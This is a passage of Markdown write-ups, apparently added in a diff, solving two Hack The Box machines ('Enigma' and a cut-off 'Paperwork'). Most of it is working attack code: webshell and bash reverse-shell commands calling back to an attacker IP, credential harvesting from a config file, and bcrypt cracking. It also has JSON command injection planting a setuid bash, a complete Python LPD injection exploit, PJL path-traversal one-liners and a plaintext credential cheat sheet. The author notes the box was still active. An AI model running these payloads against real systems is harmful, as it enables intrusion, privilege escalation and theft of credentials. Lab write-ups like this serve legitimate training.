+NameError: name 'count' is not defined   <- PoC BUG (harmless)
+```
+
+- `resp is 500` = the app errors after extracting the module — normal, the files already landed.
+- The `NameError` crash happens **before** the reverse shell is sent, so the payload is planted but the shell never fires. Two options below.
+
+---
+
+### Option A: patch the PoC bug
+
+```bash
+sed -i '1i from itertools import count' cve-2026-38751.py
+```
+
+**What it does:** `sed -i` edits in place. `1i <text>` inserts `<text>` as a new line *before* line 1. This adds the missing `from itertools import count` import that caused the crash. Re-running the PoC then fires the shell itself.
+
+---
+
+### Option B: trigger the planted webshell manually
+
+Listener (separate terminal):
+```bash
+nc -lvnp 9001
+```
+**Flags:** `-l` listen, `-v` verbose, `-n` no DNS resolution, `-p 9001` port.
+
+Verify the webshell landed:
+```bash
+curl "http://support_001.enigma.htb/modules/run/evil.php?cmd=id"
+```
+**Result:** `uid=33(www-data)` = RCE confirmed. Note the correct path is `/modules/run/evil.php`.
+
+Fire the reverse shell:
+```bash
+curl -G "http://support_001.enigma.htb/modules/run/evil.php" \
+  --data-urlencode "cmd=bash -c 'bash -i >& /dev/tcp/10.10.16.181/9001 0>&1'"
+```
+
+**What it does:** `-G` forces a GET with the data as query params. `--data-urlencode` URL-encodes the payload (needed because of spaces/special chars). The payload `bash -i >& /dev/tcp/IP/PORT 0>&1` opens an interactive bash and redirects its input/output over a TCP socket to your listener — a classic bash reverse shell.
+
+> **This curl hangs and eventually returns `504 Gateway Time-out` — that is SUCCESS, not failure.** The PHP request never completes because the reverse shell holds the connection open. Check your `nc` — you'll have `www-data@enigma`.
+
+---
+
+### Stabilize the shell
+
+```bash
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+export TERM=xterm
+```
+
+**What it does:** spawns a pseudo-terminal (PTY) so you get a more functional shell (needed later for `su`, which refuses to run without a real terminal). `export TERM=xterm` sets the terminal type so tools like `clear`/`less` work.
+
+Fuller version (optional):
+```bash
+script /dev/null -c bash
+# Ctrl+Z
+stty raw -echo; fg
+# press Enter twice
+export TERM=xterm
+```
+
+---
+
+## Phase 5 — Lateral movement (www-data → haris)
+
+### Recon: who exists, what's readable
+
+```bash
+ls /home
+find / -name "user.txt" 2>/dev/null
+cat /home/*/user.txt 2>/dev/null
+```
+
+**Result:** users `haris it kevin sarah`, but all home dirs are `Permission denied` for `www-data` → no flag yet.
+
+---
+
+### DB creds from the app config
+
+> **How did we know this file was there?** Three things:
+> 1. **The shell prompt gave away the app root.** The reverse shell landed in `www-data@enigma:~/html/openstamanager/modules/run$` — so we were already *inside* the app's directory tree. The app root is `~/html/openstamanager` (i.e. `/var/www/html/openstamanager`), read straight off the prompt.
+> 2. **`config.inc.php` is a convention.** PHP web apps almost always store DB creds in a central config file with a predictable name (`config.php`, `config.inc.php`, `.env`, `wp-config.php`, …). OpenSTAManager's is `config.inc.php`.
+> 3. **Reading web-app config for secrets is a reflex post-foothold step** — apps can't type their DB password interactively, so it's always in a file somewhere in the app.
+>
+> If you didn't know the filename, you'd find it by enumerating the app dir:
+> ```bash
+> cd ~/html/openstamanager && ls -la
+> find / -name "config*.php" 2>/dev/null
+> grep -rn "password" ~/html/openstamanager/ 2>/dev/null | grep -i db
+> ```
+
+```bash
+cat ~/html/openstamanager/config.inc.php
+```
+
+**What it does:** reads OpenSTAManager's config file, which contains DB credentials in plaintext.
+
+**Result:**
+```php
+$db_username = 'brollin';
+$db_password = 'Fri3nds@9099';
+$db_name = 'openstamanager';
+```
+> `brollin` is a **MySQL** user, not a Linux user — `su brollin` won't work.
+
+---
+
+### Dump user password hashes
+
+> **How did we know the table was `zz_users`?** In the live session this value was supplied (known from the app), not discovered — a gap worth closing. Unaided, you'd enumerate the DB first:
+> ```bash
+> # 1. list databases (if you didn't already have the name from config)
+> mysql -u brollin -p'Fri3nds@9099' -e "SHOW DATABASES;"
+>
+> # 2. list tables — scan for anything user/login/account-related
+> mysql -u brollin -p'Fri3nds@9099' openstamanager -e "SHOW TABLES;"
+>
+> # 3. inspect the interesting table's columns
+> mysql -u brollin -p'Fri3nds@9099' openstamanager -e "DESCRIBE zz_users;"
+> ```
+> Faster shortcut — query the metadata DB to find any user/password column server-wide:
+> ```bash
+> mysql -u brollin -p'Fri3nds@9099' -e \
+> "SELECT table_schema, table_name, column_name FROM information_schema.columns WHERE column_name LIKE '%pass%' OR table_name LIKE '%user%';"
+> ```
+> The loop is always: **SHOW DATABASES → SHOW TABLES → DESCRIBE → SELECT.** `zz_users` stands out because of `users` (the `zz_` prefix is OpenSTAManager's convention).
+
+```bash
+mysql -u brollin -p'Fri3nds@9099' openstamanager -e "SELECT username, password FROM zz_users;"
+```
+
+**Flag by flag:** `-u` user, `-p'...'` password (no space after `-p`), then the database name, `-e` runs the SQL and exits. The query pulls the app's user table.
+
+**Result:**
+```
+admin   $2y$10$rTJVUNyGGKPlhw2cFdf5AeDHVMhnIChddcHx2XxVLMQS2KsuSz4Pu
+haris   $2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC
+```
+
+---
+
+### Crack the haris hash (on Kali, not the target)
+
+```bash
+echo '$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC' > haris.hash
+hashcat -m 3200 haris.hash /usr/share/wordlists/rockyou.txt
+hashcat -m 3200 haris.hash /usr/share/wordlists/rockyou.txt --show
+```
+
+**What it does:** saves the hash, then `hashcat -m 3200` (mode 3200 = **bcrypt**) cracks it against the `rockyou` wordlist. `--show` re-prints the cracked result. `$2y$` prefix = bcrypt, hence `-m 3200`.
+
+**Result:** password = `bestfriends`.
+
+> If rockyou is gzipped: `gunzip /usr/share/wordlists/rockyou.txt.gz` first.
+
+---
+
+### Switch to haris
+
+```bash
+su haris
+# password: bestfriends
+cat ~/user.txt
+```
+
+**What it does:** SSH is publickey-only (`Permission denied (publickey)`), so `su` (switch user) is used from the stabilized shell. `su` needs a real PTY — that's why we ran the `pty.spawn` earlier.
+
+**Result:** `haris@enigma`, and the **user flag** (`cat ~/user.txt`).
+
+---
+
+## Phase 6 — Privilege escalation (haris → root via OliveTin)
+
+> **How did we find OliveTin in the first place?** Three overlapping signals, any one of which flags it:
+> 1. **Filesystem browsing** — an `olivetin` directory was visible in `www-data`'s home (`ls` in `~` showed `html  olivetin`). Wandering the filesystem after a shell is a routine habit.
+> 2. **`ps aux`** — a root-owned custom binary `/usr/local/bin/OliveTin` (not a standard system daemon) stands out as a privesc candidate.
+> 3. **`ss -tlnp`** — a local-only listener on `127.0.0.1:1337` (OliveTin's default port) that wasn't exposed externally.
+>
+> The generalizable post-foothold trio: **`ps aux`** (what runs, as whom) + **`ss -tlnp`** (what listens) + a look around home dirs / `/opt` / `/usr/local/bin`. Root-owned custom binaries and localhost-only services are the two patterns that most often lead to root. `linpeas.sh` automates exactly this.
+
+### Recon: what runs OliveTin, and where
+
+```bash
+ps aux | grep -i olivetin
+```
+**Result:** `root ... /usr/local/bin/OliveTin` → **runs as root** (so its actions run as root).
+
+```bash
+ss -tlnp
+ss -tlnp | grep 1337
+```
+**What it does:** `ss -tlnp` lists listening TCP sockets (`-t` tcp, `-l` listening, `-n` numeric ports, `-p` process). **Result:** OliveTin on `127.0.0.1:1337` (local only), plus MySQL on 3306.
+
+```bash
+find / -iname "config.yaml" 2>/dev/null | grep -i olivetin
+cat /etc/OliveTin/config.yaml
+```
+**What it does:** locates and reads OliveTin's config, which defines the "actions" (shell commands) it exposes.
+
+**Key config facts:**
+- `authRequireGuestsToLogin: false` → **unauthenticated** users can run actions.
+- The `Backup Database` action injects `{{ db_pass }}` (a `password`-typed, unsanitized argument) into a shell command → injection point.
+
+---
+
+### Dead-end #1: can't reach 1337 as www-data
+
+```bash
+curl -s --max-time 5 http://127.0.0.1:1337/ ; echo "---done---"
+timeout 5 bash -c 'echo > /dev/tcp/127.0.0.1/1337' && echo OPEN || echo BLOCKED
+```
+
+**What it does:** first curl tests the API (with a short timeout so it fails fast). The second uses bash's built-in `/dev/tcp` to test the port with no curl involved. `timeout 5` kills it after 5s.
+
+**Result:** `BLOCKED` — connection **timed out** (not refused). Since the port is clearly listening, a timeout on loopback = a host firewall filtering by user. **www-data is blocked; you must be haris.**
+
+Ruled out "am I in a container?":
+```bash
+cat /proc/1/cgroup          # 0::/init.scope  -> host, not docker
+ls -la /.dockerenv 2>/dev/null
+hostname                    # enigma
+id                          # uid=33(www-data)
+ip addr                     # real eth0 with box IP
+```
+
+---
+
+### Dead-end #2: wrong action and wrong JSON field
+
+Early attempts targeted the `ping_host` action with an `actionId` field:
+
+```bash
+curl -s -X POST http://127.0.0.1:1337/api/StartAction \
+  -H "Content-Type: application/json" \
+  -d '{"actionId":"ping_host","arguments":{"host":"; chmod +s /bin/bash;","count":"1"}}'
+```
+
+**Why it failed:**
+- `ping_host`'s `host` arg is `ascii_identifier`-typed → strips `;` and spaces, killing the injection.
+- Wrong API path and wrong field name (`actionId`) → server read the ID as blank: `{"code":"not_found","message":"action with ID  not found"}`.
+
+---
+
+### Enumerate the real API (as haris)
+
+> **How did we find this endpoint path?** In the live session it was supplied from prior knowledge of OliveTin — the short `/api/StartAction` guess failed and we switched to the full ConnectRPC path. Unaided, you'd find it by:
+> 1. **Reading the web UI's JavaScript** — the frontend has to name every API path it calls, so grep it:
+>    ```bash
+>    curl -s http://127.0.0.1:1337/ | grep -Eo 'src="[^"]+"'          # find JS bundles
+>    curl -s http://127.0.0.1:1337/<bundle>.js | grep -Eo '/api/[A-Za-z0-9./]+'
+>    ```
+> 2. **Browser DevTools → Network tab** — port-forward 1337 out (`ssh -L 1337:127.0.0.1:1337 ...`), click a button in the UI, and copy the exact path + JSON body the UI sends.
+> 3. **Grepping the binary / docs** — OliveTin is open source; `strings /usr/local/bin/OliveTin | grep -i 'OliveTinApiService\|/api/'` dumps the RPC method names.
+>
+> The path shape `/api/<package>.<version>.<Service>/<Method>` is the standard **ConnectRPC / gRPC-web** format — recognizing it makes the pieces predictable. That's also why the short `/api/StartAction` guess failed: the gateway routes on the full qualified name.
+
+```bash
+curl -s http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/GetDashboard \
+  -H 'Content-Type: application/json' --data '{}'
+```
+
+**What it does:** the correct endpoint is the **ConnectRPC gateway** path `/api/olivetin.api.v1.OliveTinApiService/GetDashboard`. It returns the full dashboard JSON listing every action and its `bindingId` (the real internal ID). POST with an empty body `{}`.
+
+**Result:** most actions have random UUID bindingIds, but `Backup Database` keeps `bindingId: backup_database` (because its config had an explicit `id:`).
+
+Isolate it:
+```bash
+curl -s http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/GetDashboard \
+  -H 'Content-Type: application/json' --data '{}' | tr ',' '\n' | grep -B1 'Backup Database'
+```
+**What it does:** `tr ',' '\n'` splits the JSON onto separate lines; `grep -B1` shows the matching line plus the one before it (the bindingId sits just above the title).
+
+---
+
+### Isolating the field-name bug
+
+The ID was right but requests still failed. Test with a trivial known-good action to isolate value-vs-format:
+
+```bash
+# actionId -> FAILS (blank ID)
+curl -s -X POST -H 'Content-Type: application/json' -d '{"actionId":"date"}' \
+  http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/StartAction
+# {"code":"not_found","message":"action with ID  not found"}
+
+# bindingId -> WORKS
+curl -s -X POST -H 'Content-Type: application/json' -d '{"bindingId":"date"}' \
+  http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/StartAction
+# {"executionTrackingId":"..."}
+```
+
+**Conclusion:** the correct field is **`bindingId`**, not `actionId`.
+
+> **Reusable lesson:** when an API says "ID not found" but the ID definitely exists, test the request *shape* with a trivial known-good value to find out whether it's the value or the format that's wrong.
+
+---
+
+### Build the injection payload (paste-safe method)
+
+```bash
+cat > /tmp/p.json << 'EOF'
+{"bindingId":"backup_database","arguments":[{"name":"db_user","value":"backup_svc"},{"name":"db_pass","value":"x' ; install -m 4755 /bin/bash /tmp/.bs ; #"},{"name":"db_name","value":"production"}]}
+EOF
+cat /tmp/p.json
+```
+
+**What it does:** writes the request body to a file (heredoc), then `cat`s it to confirm it's intact. Writing to a file avoids **bracketed-paste mangling** — in a raw reverse shell, pasting a long line full of quotes gets corrupted; a file sidesteps that entirely.
+
+**How the `db_pass` value injects** against the action's `mysqldump -u ... -p'{{ db_pass }}' ...`:
+- `x'` — closes the single quote wrapping the password.
+- `; install -m 4755 /bin/bash /tmp/.bs ;` — runs as its own command, as root. `install -m 4755` copies `/bin/bash` to `/tmp/.bs` with mode `4755` = the **setuid bit** (`4`) + `rwxr-xr-x`. A setuid-root binary runs with root's privileges.
+- `#` — comments out the rest of the original command line so nothing errors.
+
+---
+
+### Fire it
+
+```bash
+curl -s -X POST -H 'Content-Type: application/json' --data @/tmp/p.json \
+  http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/StartAction
+```
+
+**Flag by flag:** `-X POST` (method), `-H` (JSON content type), `--data @/tmp/p.json` (send the file's contents as the body).
+
+**Result:** `{"executionTrackingId":"8cec4cc1-..."}` = the action ran successfully as root, and the injected `install` command executed.
+
+---
+
+### Become root
+
+```bash
+ls -la /tmp/.bs
+```
+**Result:** `-rwsr-xr-x 1 root root ... /tmp/.bs` — the `s` in `rws` confirms the setuid bit is set and it's owned by root.
+
+```bash
+/tmp/.bs -p
+id
+cat /root/root.txt
+```
+
+**What it does:** runs the setuid bash with **`-p`** (privileged mode). Without `-p`, bash drops its effective UID back to the real user (haris) on startup; `-p` keeps `euid=0`, giving a root shell.
+
+**Result:**
+```
+uid=1000(haris) gid=1000(haris) euid=0(root) ...
+```
+`euid=0(root)` = root. `cat /root/root.txt` = **root flag**. (Watch the space: `cat /root/root.txt`, not `cat/root/root.txt`.)
+
+---
+
+## Appendix A — Handling box resets
+
+The IP changed twice. On reset, only the *shell* is gone — all creds/passwords are static. Quick re-entry:
+
+```bash
+# fix /etc/hosts
+sudo sed -i '/enigma.htb/d' /etc/hosts
+echo "<NEW_IP>  enigma.htb mail001.enigma.htb support_001.enigma.htb" | sudo tee -a /etc/hosts
+
+# re-plant + catch shell
+nc -lvnp 9001    # terminal 1
+python3 cve-2026-38751.py admin Ne3s4rtars78s http://support_001.enigma.htb --lhost 10.10.16.181 --lport 9001   # terminal 2
+curl "http://support_001.enigma.htb/modules/run/evil.php?cmd=id"   # confirm webshell
+curl -G "http://support_001.enigma.htb/modules/run/evil.php" --data-urlencode "cmd=bash -c 'bash -i >& /dev/tcp/10.10.16.181/9001 0>&1'"
+
+# straight to haris (creds unchanged)
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+export TERM=xterm
+su haris          # bestfriends
+
+# straight to root
+cat > /tmp/p.json << 'EOF'
+{"bindingId":"backup_database","arguments":[{"name":"db_user","value":"backup_svc"},{"name":"db_pass","value":"x' ; install -m 4755 /bin/bash /tmp/.bs ; #"},{"name":"db_name","value":"production"}]}
+EOF
+curl -s -X POST -H 'Content-Type: application/json' --data @/tmp/p.json http://127.0.0.1:1337/api/olivetin.api.v1.OliveTinApiService/StartAction
+/tmp/.bs -p
+cat /root/root.txt
+```
+
+---
+
+## Appendix B — Credential / value cheat sheet
+
+| Item | Value |
+|------|-------|
+| Kevin webmail | `kevin : Enigma2024!` |
+| Sarah webmail | `sarah : Enigma2024!` (reused) |
+| OpenSTAManager admin | `admin : Ne3s4rtars78s` |
+| MySQL (from config.inc.php) | `brollin : Fri3nds@9099` |
+| haris (cracked bcrypt) | `haris : bestfriends` |
+| OliveTin action bindingId | `backup_database` |
+| OliveTin injection field | `db_pass` (unsanitized, `password` type) |
+| OliveTin API endpoint | `/api/olivetin.api.v1.OliveTinApiService/StartAction` |
+| OliveTin JSON id field | `bindingId` (NOT `actionId`) |
+
+---
+
+## Appendix C — Gotchas that cost time
+
+1. **Vhost fuzzing was a dead-end** — `mail001`/`support_001` aren't in wordlists; they're leaked via NFS.
+2. **Roundcube 1.6.16 is patched** — chasing its CVEs is a rabbit hole; the value is the reused password.
+3. **Manual module ZIP failed** — needs a `MODULE` descriptor; shell lands at `/modules/run/evil.php`.
+4. **PoC `resp is 500` + `NameError` are harmless** — the payload lands; trigger the shell manually or patch the import.
+5. **Reverse-shell trigger returns 504** — that's success (connection held open), not failure.
+6. **1337 blocked for www-data** — host firewall by uid; you must be `haris`.
+7. **API field is `bindingId`, not `actionId`** — isolate with a trivial known-good action (`date`).
+8. **Raw-shell paste mangling** — write payloads to a file with a heredoc, send with `--data @file`.
+9. **SUID bash needs `-p`** — otherwise it drops back to the calling user.
+
+
+# Hack The Box — Paperwork (Season 11) — Full Writeup
+
+- **Box:** Paperwork
+- **OS:** Linux (Ubuntu 25.10)
+- **Difficulty:** Easy
+- **Domain:** `paperwork.htb`
+- **Chain:** LPD command injection → PJL path traversal → `SCM_RIGHTS` fd leak → password reuse
+- **Flags:** user `[REDACTED]`, root `[REDACTED]`
+
+> Note: this machine was still **active** when I did it. Keep this writeup private until it retires — publishing solutions for active boxes goes against HTB's rules.
+
+> IPs in this writeup change per instance. Mine were:
+> - Target: `10.129.117.181` (earlier also `10.129.248.117` / `10.129.116.155`)
+> - My VPN (`tun0`): `10.10.16.181`
+
+---
+
+## 0. Method I stuck to
+
+The one rule I followed the whole way: **read the source, confirm from the box, then exploit.** Every service on this box exposes (or leaks) its own Python source, so at no point did I need to trust a guess or a public writeup's payload. Where I *did* guess (e.g. "9100 is PJL", "1337 is the root service"), I flagged it as a guess and then proved or disproved it against the actual target. That discipline caught two wrong assumptions before they cost me time (see §5.1 and §6.1).
+
+---
+
+## 1. Recon
+
+### 1.1 Nmap
+
+```bash
+nmap -p- -sCV -T4 paperwork.htb
+```
+
+Result (trimmed):
+
+```
+22/tcp   open  ssh      OpenSSH 10.0p2 Ubuntu 5ubuntu5.4
+80/tcp   open  http     nginx 1.28.0 (Ubuntu)
+1515/tcp open  ifor-protocol?
+|   Archive_Printer is ready and printing.
+```
+
+Three ports:
+
+- **22** — SSH. Nothing to do here until I have a key/creds.
+- **80** — nginx, redirects to the `paperwork.htb` vhost. A static "Document Archiving Service" intranet page.
+- **1515** — nmap can't identify it (`ifor-protocol?` with a `?`). The banner `Archive_Printer is ready and printing.` is the tell: it's a **printer** service. nmap's guess of "ifor-protocol" is just from the port number and is wrong.
+
+Add the host to `/etc/hosts`:
+
+```bash
+echo "10.129.117.181 paperwork.htb" | sudo tee -a /etc/hosts
+```
+
+**Environment gotcha (HTB VPN):** this box negotiates the large post-quantum `mlkem768x25519` SSH key exchange, whose oversized KEX packet can get black-holed by the VPN's default MTU. If SSH hangs later, set:
+
+```bash
+sudo ip link set dev tun0 mtu 1300
+```
+
+### 1.2 Getting the service source
+
+The web app references an archive/spooler and links to a downloadable archive. Pulling it gave me a zip containing the source of the 1515 service:
+
+```
+paperwork-archive-v1.02.zip  ->  server.py
+```
+
+`server.py` is the source for the custom service on **port 1515**. Reading it is the whole point — that's where the first bug lives.
+
+---
+
+## 2. Understanding port 1515 (LPD)
+
+### 2.1 What LPD / RFC 1179 is
+
+**LPD (Line Printer Daemon)** is an old BSD network-printing protocol, normally on TCP **515** (this box put a custom one on **1515**). It's documented in **RFC 1179** (August 1990, "Informational" — written *after* the fact to describe what BSD already did, which is why implementations vary).
+
+How it works on the wire, over one TCP connection:
+
+1. **Command byte** — first byte tells the daemon the operation:
+   - `\x01` print waiting jobs
+   - `\x02` receive a job  ← the interesting one
+   - `\x03` / `\x04` send queue state (short/long)
+   - `\x05` remove jobs
+   Immediately after that byte, on the same line, is the **queue name**, newline-terminated.
+2. Inside "receive a job", a second-level sub-command byte:
+   - `\x02` receive **control file**
+   - `\x03` receive **data file**
+   each followed by `<count> <n>` (bytes to expect, then a filename).
+3. The **control file** carries metadata, one field per line, keyed by a leading capital letter: `H` host, `P` user, **`J` job name**, `C` class, etc.
+4. The server ACKs each step with a single `\x00` byte (`OK`); non-zero = error.
+
+The `J` (job name) field was designed in 1990 to be a harmless label shown next to your job in the queue. Nobody imagined a daemon would feed it to a shell.
+
+### 2.2 The bug in server.py
+
+```python
+def handle_print_job(self, data):
+    queue = data[1:].decode().strip()
+    if queue not in VALID_QUEUE:      # VALID_QUEUE from env; real queue = archive_intake
+        self.sock.send(b'\x01'); return
+    self.sock.send(b'\x00')
+    while True:
+        chunk = self.sock.recv(1024)
+        ...
+        if subcommand == 2:  # control file
+            ...
+            job_name = "Unknown"
+            for line in decoded_content.split('\n'):
+                line = line.strip()
+                if line.startswith('J'):
+                    job_name = line[1:]
+                    break
+            subprocess.Popen(f"echo 'Archive: {job_name}' >> /tmp/archive.log", shell=True)
+```
+
+`job_name` comes straight from the attacker-controlled `J` line and is interpolated into a string executed with `shell=True` — i.e. handed to `/bin/sh -c`. Classic **command injection**. The server *thinks* it runs:
+
+```
+echo 'Archive: <job_name>' >> /tmp/archive.log
+```
+
+so I break out of the single-quoted string, run my command, and re-open a quote so the trailing `' >> ...` stays valid.
+
+---
+
+## 3. Foothold: LPD command injection → `lp` shell
+
+### 3.1 Payload design
+
+Injected `J` value:
+
+```
+x'; bash -c 'bash -i >& /dev/tcp/10.10.16.181/9001 0>&1'; echo '
+```
+
+which expands to:
+
+```
+echo 'Archive: x'; bash -c 'bash -i >& /dev/tcp/10.10.16.181/9001 0>&1'; echo '' >> /tmp/archive.log
+```
+
+The `bash -c '...'` wrapper is needed because `>&` and `/dev/tcp` are bash-isms — plain `/bin/sh` won't do that redirect.
+
+### 3.2 Exploit script
+
+```python
+#!/usr/bin/env python3
+import socket
+
+TARGET = "10.129.116.155"   # box
+LHOST  = "10.10.16.181"     # tun0
+LPORT  = 9001
+QUEUE  = "archive_intake"
+
+payload = f"x'; bash -c 'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1'; echo '"
+control = f"H{TARGET}\nJ{payload}\n"
+header  = b"\x02" + f"{len(control)} cfA001exploit\n".encode()
+
+s = socket.socket(); s.settimeout(10)
+s.connect((TARGET, 1515))
+s.send(b"\x02" + QUEUE.encode() + b"\n")   # select queue
+s.send(header)                              # control-file header
+s.recv(1)                                   # WAIT for the \x00 ack (critical)
+s.send(control.encode())                    # deliver J line -> injection fires
+try: s.recv(1)
+except Exception: pass
+s.close()
+print("[+] sent")
+```
+
+**The one thing that trips people:** you must send the header, **wait for the `\x00` ack**, and *only then* send the control-file content. Send them together and the content gets swallowed into the header `recv()` and it hangs. The other failure mode is a wrong queue name (`archive_intake`).
+
+### 3.3 Run it
+
+```bash
+# terminal 1
+nc -lvnp 9001
+# terminal 2
+python3 exploit.py
+```
+
+Caught a shell as **lp**. Stabilise:
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Ctrl-Z
+stty raw -echo; fg
+export TERM=xterm
+```
+
+---
+
+## 4. Post-foothold enumeration (as `lp`)
+
+```bash
+ss -tlnp
+```
+
+```
+127.0.0.1:9100   LISTEN                # mystery service, localhost only
+0.0.0.0:1515     users:python3 pid=992 # the LPD service I came in through (I own it -> I can see it)
+127.0.0.1:1337   LISTEN                # another mystery service, localhost only
+0.0.0.0:22 / 0.0.0.0:80 ...
+```
+
+```bash
+ps aux   # (full version needed — first tries were truncated)
+```
+
+Relevant processes:
+
+```
+root       974  python3 /root/staging/CorpoSite/app.py
+archivist  989  python3 ...                       # runs as archivist
+lp         992  python3 /opt/LPDServer/server.py  # my entry service
+root       ...  several root python procs
+```
+
+**Important reasoning note (what `ss`/`ps` do and don't prove):** the `9100` and `1337` socket lines had a *blank* process column because they're owned by other users and, as `lp`, the kernel won't show me process info for sockets I don't own. So `ss` gave me the ports but **not** the owning PIDs. `ps` lists processes but doesn't map them to ports. So "989/archivist owns 9100" was an **inference**, not a proven fact at this point — confirmed later only when writing to archivist's files through 9100 actually worked.
+
+---
+
+## 5. Privesc to `archivist`: PJL path traversal
+
+### 5.1 Confirming 9100 is PJL (fingerprint by behaviour)
+
+I assumed 9100 = PJL from the port convention (9100 is the universal raw-print / JetDirect port) and the printing theme — but assumption isn't proof, so I probed it:
+
+```bash
+python3 -c 'import socket;s=socket.socket();s.connect(("127.0.0.1",9100));s.settimeout(5);s.send(b"\x1b%-12345X@PJL INFO ID\r\n\x1b%-12345X");print(s.recv(4096))'
+# b'HP LASERJET 4ML\r\n'
+```
+
+Why this **proves** it's PJL:
+
+- `\x1b%-12345X` is the PJL **UEL** (Universal Exit Language) sequence — a fixed HP-defined marker that means "a PJL command starts/ends here". Nothing but PJL recognises it.
+- `@PJL INFO ID` means "printer, identify yourself."
+- It replied with a **printer model string** — the exact protocol-correct response only a PJL speaker gives. A web server / SSH / random service would error, ignore, or banner differently.
+
+So 9100 is a Python service **emulating** an HP LaserJet 4ML over PJL.
+
+### 5.2 Why PJL matters — the FS commands
+
+PJL isn't just for printing; it has filesystem commands for the printer's onboard storage (the `0:` volume):
+
+- `FSUPLOAD` — read a file *off* the printer
+- `FSDOWNLOAD` — write a file *onto* the printer
+- `FSDIRLIST` — list a directory
+- `FSMKDIR` — make a directory
+
+On a real printer these are scoped to `0:/`. On this emulator, they weren't.
+
+### 5.3 Confirming the traversal + enumerating
+
+Directory list of the volume root:
+
+```bash
+python3 -c 'import socket;s=socket.socket();s.connect(("127.0.0.1",9100));s.settimeout(5);s.send(b"\x1b%-12345X@PJL FSDIRLIST NAME=\"0:\\\" ENTRY=1 COUNT=20\r\n\x1b%-12345X");print(s.recv(8192).decode(errors="ignore"))'
+```
+
+```
+. TYPE=DIR
+.. TYPE=DIR
+logs TYPE=DIR SIZE=4096
+jetdirect.py TYPE=FILE SIZE=5119   # <- the emulator's own source
+```
+
+Read `/etc/passwd` via traversal:
+
+```bash
+python3 -c 'import socket;s=socket.socket();s.connect(("127.0.0.1",9100));s.settimeout(5);s.send(b"\x1b%-12345X@PJL FSUPLOAD NAME=\"0:/../../../../../../etc/passwd\"\r\n\x1b%-12345X");print(s.recv(8192).decode(errors="ignore"))'
+```
+
+Traversal works. Key line:
+
+```
+archivist:x:1000:1000:archivist:/home/archivist:/bin/bash
+```
+
+So archivist's home is `/home/archivist` and their shell is `/bin/bash` (login will work).
+
+### 5.4 Reading the emulator source (jetdirect.py)
+
+`jetdirect.py` isn't on my filesystem as `lp` — it lives in the PJL service's working dir (the `0:/` volume, which maps to `/home/archivist/printer/`). Read it *through* FSUPLOAD:
+
+```bash
+python3 -c 'import socket;s=socket.socket();s.connect(("127.0.0.1",9100));s.settimeout(5);s.send(b"\x1b%-12345X@PJL FSUPLOAD NAME=\"0:/jetdirect.py\"\r\n\x1b%-12345X");print(s.recv(16384).decode(errors="ignore"))'
+```
+
+The bug, confirmed in source:
+
+```python
+def _translate(self, path):
+    clean = path.replace("0:", "").replace("\\", "/").lstrip("/")
+    return os.path.normpath(os.path.join(self._root, clean))
+```
+
+It strips `0:`, flips backslashes, strips leading slashes — but **never removes `../`**. `normpath(join(root, clean))` then happily resolves the `../` out of the root. A correct version would verify the resolved path still starts with `self._root`.
+
+The source also answered three questions before I wrote anything:
+
+1. **Does `FSDOWNLOAD` create parent dirs?** Yes — `os.makedirs(os.path.dirname(target), exist_ok=True)`. So no separate `FSMKDIR` for `.ssh` needed.
+2. **Overwrite or append?** Overwrite — `open(target, "wb")`.
+3. **Where is `0:/`?** Launched with a root-dir arg; log path hardcoded to `/home/archivist/printer/logs/commands.log`, so `0:/` = `/home/archivist/printer/`.
+
+And crucially, the **argument order** the download handler expects:
+
+```python
+m = re.search(r'NAME\s*=\s*"([^"]+)"\s*SIZE\s*=\s*(\d+)', command, re.I)
+```
+
+→ `NAME="..." SIZE=...` in **that order** (NAME first). My first draft had SIZE first and would have failed the regex → `FILEERROR=1`. Reading the source caught it.
+
+Also noted: every command line is logged to `commands.log` (`logging.info(f"Command: {line}")`) — irrelevant to the exploit but it becomes the trigger for the *root* stage (§6).
+
+### 5.5 Writing my SSH key
+
+Generate a keypair on my box:
+
+```bash
+ssh-keygen -t ed25519 -f archivist_key -N ""
+cat archivist_key.pub
+# ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO00iOeF3MQ1fnPDPVi9aYIlsSF5PklJBNNVdwR7ZJ03 haems@haems
+```
+
+**Two things I tried that failed first (documenting them):**
+
+1. First `writekey.py` used bytes `%`-formatting: `b"...%-12345X...SIZE=%d..." % (...)`. The `%X` inside the UEL sequence made Python try to interpret it as a format spec → `TypeError: %X format: an integer is required, not bytes`. **Fix:** don't use `%`-formatting at all; build the bytes by concatenation.
+2. The heredoc mangled the long `PUBKEY = b"..."` line (swallowed the start). **Fix:** write the pubkey to its own file and read it in, so the key never has to survive being embedded in a Python string inside a heredoc.
+
+Working version:
+
+```bash
+echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO00iOeF3MQ1fnPDPVi9aYIlsSF5PklJBNNVdwR7ZJ03 haems@haems' > /tmp/k.pub
+
+cat > /tmp/writekey.py << 'EOF'
+import socket
+with open("/tmp/k.pub","rb") as f:
+    PUBKEY = f.read()
+    if not PUBKEY.endswith(b"\n"): PUBKEY += b"\n"
+TARGET = b"0:/../../../../../../home/archivist/.ssh/authorized_keys"
+cmd = b"\x1b%-12345X@PJL FSDOWNLOAD NAME=\"" + TARGET + b"\" SIZE=" + str(len(PUBKEY)).encode() + b"\r\n"
+s = socket.socket(); s.connect(("127.0.0.1", 9100)); s.settimeout(5)
+s.send(cmd + PUBKEY)
+try: print(s.recv(4096).decode(errors="ignore"))
+except Exception: pass
+s.close()
+print("[+] sent")
+EOF
+python3 /tmp/writekey.py     # -> OK
+```
+
+Note: `SIZE` must exactly equal the byte count (the script computes it with `len()`), and no trailing UEL after the key — the handler reads precisely `SIZE` bytes straight after the command line, so an extra UEL would corrupt the count.
+
+Verify the write:
+
+```bash
